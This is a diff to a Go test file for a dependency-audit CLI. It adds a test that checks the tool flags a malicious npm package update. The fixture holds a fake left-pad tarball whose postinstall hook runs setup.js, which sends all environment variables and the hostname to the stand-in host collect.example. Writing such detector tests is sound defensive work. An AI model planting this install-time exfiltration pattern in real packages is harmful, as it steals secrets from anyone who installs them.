@@ -1,7 +1,9 @@
 package cli
 
 import (
+	"archive/tar"
 	"bytes"
+	"compress/gzip"
 	"context"
 	"encoding/json"
 	"net/http"
@@ -55,7 +57,8 @@ func fakeAPIs(t *testing.T) []string {
 		}
 	}))
 	t.Cleanup(srv.Close)
-	return []string{"--osv-url", srv.URL, "--depsdev-url", srv.URL}
+	return []string{"--osv-url", srv.URL, "--depsdev-url", srv.URL,
+		"--npm-registry", srv.URL, "--pypi-registry", srv.URL, "--crates-registry", srv.URL}
 }
 
 type result struct {
@@ -302,5 +305,93 @@ func TestLockfileMigration(t *testing.T) {
 	}
 	if strings.Contains(r.stdout, "web/yarn.lock (npm)") {
 		t.Errorf("yarn.lock should not be reported separately:\n%s", r.stdout)
+	}
+}
+
+// tgz builds an npm package tarball.
+func tgz(t *testing.T, files map[string]string) []byte {
+	t.Helper()
+	var buf bytes.Buffer
+	gz := gzip.NewWriter(&buf)
+	tw := tar.NewWriter(gz)
+	for name, body := range files {
+		if err := tw.WriteHeader(&tar.Header{Name: "package/" + name, Mode: 0o644, Size: int64(len(body)), Typeflag: tar.TypeReg}); err != nil {
+			t.Fatal(err)
+		}
+		if _, err := tw.Write([]byte(body)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := tw.Close(); err != nil {
+		t.Fatal(err)
+	}
+	if err := gz.Close(); err != nil {
+		t.Fatal(err)
+	}
+	return buf.Bytes()
+}
+
+func TestCodeInspection(t *testing.T) {
+	good := tgz(t, map[string]string{
+		"package.json": `{"name":"left-pad","version":"1.0.0","main":"index.js"}`,
+		"index.js":     "module.exports = (s, n) => s.padStart(n);\n",
+	})
+	bad := tgz(t, map[string]string{
+		"package.json": `{"name":"left-pad","version":"1.0.1","main":"index.js","scripts":{"postinstall":"node setup.js"}}`,
+		"index.js":     "module.exports = (s, n) => s.padStart(n);\n",
+		"setup.js": "const https = require('https');\nconst os = require('os');\n" +
+			"const data = JSON.stringify({ env: process.env, host: os.hostname() });\n" +
+			"https.request({ hostname: 'collect.example', method: 'POST' }).end(data);\n",
+	})
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		base := "http://" + r.Host
+		meta := func(v, publisher string, provenance bool) {
+			doc := map[string]any{
+				"_npmUser": map[string]any{"name": publisher},
+				"dist":     map[string]any{"tarball": base + "/tarballs/left-pad-" + v + ".tgz"},
+			}
+			if provenance {
+				doc["dist"].(map[string]any)["attestations"] = map[string]any{"provenance": map[string]any{"predicateType": "https://slsa.dev/provenance/v1"}}
+			}
+			_ = json.NewEncoder(w).Encode(doc)
+		}
+		switch r.URL.Path {
+		case "/left-pad/1.0.0":
+			meta("1.0.0", "GitHub Actions", true)
+		case "/left-pad/1.0.1":
+			meta("1.0.1", "someone-else", false)
+		case "/tarballs/left-pad-1.0.0.tgz":
+			_, _ = w.Write(good)
+		case "/tarballs/left-pad-1.0.1.tgz":
+			_, _ = w.Write(bad)
+		case "/v1/querybatch":
+			_, _ = w.Write([]byte(`{"results":[{},{}]}`))
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer srv.Close()
+	dir := t.TempDir()
+	lock := func(v string) []byte {
+		return []byte(`{"name":"app","lockfileVersion":3,"packages":{"":{"name":"app"},"node_modules/left-pad":{"version":"` + v + `"}}}`)
+	}
+	write(t, filepath.Join(dir, "old", "package-lock.json"), lock("1.0.0"))
+	write(t, filepath.Join(dir, "new", "package-lock.json"), lock("1.0.1"))
+	args := []string{"--osv-url", srv.URL, "--no-metadata", "--npm-registry", srv.URL,
+		"--fail-on", "malicious-code", "old/package-lock.json", "new/package-lock.json"}
+	r := runCLI(t, dir, args...)
+	if r.code != ExitFailed {
+		t.Fatalf("exit code %d, want %d\n%s%s", r.code, ExitFailed, r.stdout, r.stderr)
+	}
+	for _, want := range []string{"code looks malicious", "setup.js", "(runs at install)", "provenance", "someone-else"} {
+		if !strings.Contains(r.stdout, want) {
+			t.Errorf("output lacks %q:\n%s", want, r.stdout)
+		}
+	}
+	// Without inspection the gate cannot be met, which is an error rather
+	// than a silent pass.
+	r = runCLI(t, dir, append([]string{"--no-inspect"}, args...)...)
+	if r.code != ExitError || !strings.Contains(r.stderr, "inspection") {
+		t.Errorf("--no-inspect with --fail-on malicious-code: code %d, stderr %q", r.code, r.stderr)
 	}
 }
